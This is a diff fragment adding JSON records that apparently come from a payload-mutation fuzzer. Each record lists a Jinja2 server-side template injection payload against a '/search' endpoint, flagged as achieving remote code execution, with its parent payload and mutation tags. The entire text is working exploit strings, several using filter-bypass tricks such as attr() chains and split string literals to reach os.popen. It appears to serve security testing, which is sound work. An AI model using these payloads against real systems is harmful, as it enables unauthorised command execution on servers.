+    "payload": "{{request|attr('application')|attr('__globals__')|attr('__getitem__')('__builtins__')|attr('__getitem__')('__import__')('os')|attr('popen')('id')|attr('read')()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_filter_bypass"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 6,
+    "discovery_time": 1775324227.4884531
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('i\"\"d').read()}}';system('id');//",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "polyglot",
+      "concat_break"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 6,
+    "discovery_time": 1775324227.535563
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['o'+'s'].popen('id').read()}}';system('id');//",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "polyglot",
+      "ssti_concat"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 6,
+    "discovery_time": 1775324227.58543
+  },
+  {
+    "payload": "{{lipsum.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_filter_bypass",
+      "ssti_class_traverse"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 6,
+    "discovery_time": 1775324228.0253282
+  },
+  {
+    "payload": "{{request|attr('application')|attr('__globals__')|attr('__getitem__')('__builtins__')|attr('__getitem__')('__import__')('os')|attr('popen')('id')|attr('read')()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_filter_bypass"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 6,
+    "discovery_time": 1775324229.9135191
+  }
+]
